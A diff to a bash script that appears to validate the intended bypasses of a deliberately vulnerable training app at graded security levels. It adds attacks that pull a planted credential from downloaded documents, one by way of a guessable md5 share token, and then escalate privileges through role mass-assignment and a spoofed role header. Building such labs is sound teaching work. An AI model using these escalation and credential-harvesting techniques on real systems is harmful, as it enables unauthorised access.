@@ -7,8 +7,8 @@
 #   LEVEL=high       BASE=http://127.0.0.1:3000 bash scripts/attack.sh
 #   LEVEL=impossible BASE=http://127.0.0.1:3000 bash scripts/attack.sh
 #
-# low/medium/high must all end 16/16: every level has a real bypass, which is
-# what makes the ladder a ladder instead of a switch. impossible must end 0/16.
+# low/medium/high must all end 18/18: every level has a real bypass, which is
+# what makes the ladder a ladder instead of a switch. impossible must end 0/18.
 #
 # Run it against a freshly started instance: the attacks change passwords and
 # clearance, so state from one level leaks into the next.
@@ -291,6 +291,42 @@ case "$LEVEL" in
           UNIT=$(get "/api/units/3" "$TOKEN") ;;
 esac
 check unit-roster-escalation "$UNIT"
+
+say "17. credential in a downloaded document"
+case "$LEVEL" in
+  low)    DOC=$(curl -s "$BASE/api/library/1/download" -H "Authorization: Bearer $TOKEN") ;;
+  medium) DOC=$(curl -s "$BASE/api/library/1/download?share=$(md5 1)" -H "Authorization: Bearer $TOKEN") ;;
+  high)   DOC=$(curl -s "$BASE/api/library/search?q=RedZone" -H "Authorization: Bearer $TOKEN") ;;
+  *)      DOC="$(curl -s "$BASE/api/library/1/download" -H "Authorization: Bearer $TOKEN")
+$(curl -s "$BASE/api/library/search?q=RedZone" -H "Authorization: Bearer $TOKEN")" ;;
+esac
+if printf '%s' "$DOC" | grep -q 'RedZone!2026'; then
+  if [ "$EXPECT" = "blocked" ]; then
+    fail "doc-credential-leak leaked the enclave credential at $LEVEL"
+  else
+    pass "doc-credential-leak enclave credential recovered from the file"
+  fi
+else
+  if [ "$EXPECT" = "blocked" ]; then
+    pass "doc-credential-leak held"
+  else
+    fail "doc-credential-leak no credential in the document (got: $(printf '%s' "$DOC" | head -c 140))"
+  fi
+fi
+
+say "18. red zone pivot"
+RZ_TOKEN=$(post /api/redzone/login '' '{"username":"r.okafor","password":"RedZone!2026"}' | field "d.get('token','')")
+case "$LEVEL" in
+  low)    [ -n "$RZ_TOKEN" ] && patch /api/redzone/profile "$RZ_TOKEN" '{"role":"OPERATOR"}' > /dev/null ;;
+  medium) [ -n "$RZ_TOKEN" ] && curl -s -X PATCH "$BASE/api/redzone/profile?role=OPERATOR" \
+            -H 'Content-Type: application/json' -H "Authorization: Bearer $RZ_TOKEN" -d '{}' > /dev/null ;;
+esac
+if [ "$LEVEL" = "high" ]; then
+  CONSOLE=$(curl -s "$BASE/api/redzone/console" -H "Authorization: Bearer $RZ_TOKEN" -H 'x-rz-role: OPERATOR')
+else
+  CONSOLE=$(get /api/redzone/console "$RZ_TOKEN")
+fi
+check redzone-pivot "$CONSOLE"
 
 say "scoreboard"
 CHALLENGES=$(get /api/challenges)
